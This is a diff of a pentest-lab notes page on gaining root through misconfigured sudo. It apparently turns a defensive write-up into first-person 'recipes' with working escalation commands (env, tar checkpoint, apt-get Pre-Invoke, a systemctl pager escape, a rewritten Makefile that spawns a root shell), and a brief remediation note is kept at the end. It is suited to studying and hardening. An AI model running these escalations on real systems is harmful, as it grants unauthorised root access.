@@ -1,40 +1,45 @@
-# Privilege Escalation — sudo Misconfiguration
+# sudo Misconfiguration
 
-The single most common root path in the lab set (~12 hosts). `sudo -l` revealed a command
-the low-privilege user could run as root, and that command could be coerced into executing
-an arbitrary shell or writing arbitrary files.
+My number-one root path — ~12 of 38 boxes. `sudo -l` lists what I can run as root; if that
+binary can spawn a shell, read/write arbitrary files, or run a sub-command, it's over.
 
-## Patterns exploited
+```bash
+sudo -l                      # the check. do it first, every box.
+```
 
-- **GTFOBins-style binaries** allowed via sudo: `env`, `tar`, `apt-get`, `composer`,
-  `service`, `make`, `systemctl`, `gcore`, and others. Each has a documented escape:
-  - `env` → `sudo env /bin/sh`
-  - `tar` → checkpoint/wildcard action to run a command
-  - `apt-get` → `Pre-Invoke` config hook
-  - `service` / path traversal → spawn `/bin/sh`
-  - `systemctl status` → escape the `less` pager into a shell
-  - `gcore` → dump a privileged process's memory to recover secrets
-  - `composer` / `make` → run a script step from an attacker-writable manifest/Makefile
-- **Writable target + sudo-run script.** Where sudo allowed running a *specific script or
-  manifest that the user could edit* (`app.rb`, `composer.json`, a `Makefile`), the script
-  was modified to spawn a root shell. (Overlaps with
-  [writable services & scripts](writable-services-scripts.md).)
-- **Restricted sudo, bypassed indirectly.** When direct shell spawns were blacklisted
-  (`!/bin/bash`, `!/bin/sh`), a permitted `systemctl daemon-reload`/`restart` on a writable
-  unit still achieved execution.
-- **Full privileges.** Some hosts simply granted `(ALL) ALL` or `sudo /bin/bash`.
+## The recipes I actually used
 
-## Root cause
+Each of these was a real path; all are on [GTFOBins](https://gtfobins.github.io/) under
+*Sudo*. The shape is always: *allowed binary → documented escape → root*.
 
-Over-broad sudoers entries: dangerous binaries, scripts the invoking user can modify, or
-blanket `ALL` grants — violating least privilege.
+```bash
+sudo env /bin/sh                         # env: direct shell
+sudo tar -cf /dev/null x --checkpoint=1 --checkpoint-action=exec=/bin/sh   # tar
+sudo apt-get update -o APT::Update::Pre-Invoke::=/bin/sh                    # apt-get
+sudo systemctl status trre               # systemctl: !sh to escape the less pager
+# gcore <pid>  → dump a root process's memory to recover a plaintext secret
+```
 
-## Defensive remediation
+**Writable target run via sudo.** When sudo let me run a *specific script/manifest I could
+edit* (`app.rb`, `composer.json`, a `Makefile`), I put the shell in the file it runs:
 
-- **Grant the narrowest command possible**, never a GTFOBins-listed binary, and never a
-  script/manifest writable by the invoking user.
-- **Audit sudoers against GTFOBins**; prefer purpose-built, non-interactive wrapper scripts
-  owned by root with no shell-escape surface.
-- Use `NOEXEC`, `secure_path`, and avoid wildcards in sudoers.
-- **Log and alert** on sudo use; review `sudo -l` output as part of host hardening.
-- Remove blanket `(ALL) ALL` grants from service and application users entirely.
+```bash
+# e.g. sudo make install  where the Makefile is writable:
+printf 'install:\n\t/bin/bash -p\n' > Makefile && sudo make install
+```
+
+**Restricted sudo, bypassed.** Where direct shells were blacklisted (`!/bin/bash`,
+`!/bin/sh`) but I could `systemctl daemon-reload` + `restart` a **writable** unit, the unit
+*was* the escape — see
+[writable services & scripts](writable-services-scripts.md).
+
+## Root cause & fix
+
+Over-broad sudoers: a GTFOBins-listed binary, a user-writable target script, or a blanket
+`(ALL) ALL`.
+
+**Fix (blue team):** grant the narrowest possible command, never a shell-escapable binary
+or a user-writable script; drop blanket grants; log sudo use and audit sudoers against
+GTFOBins.
+
+*— boaz*
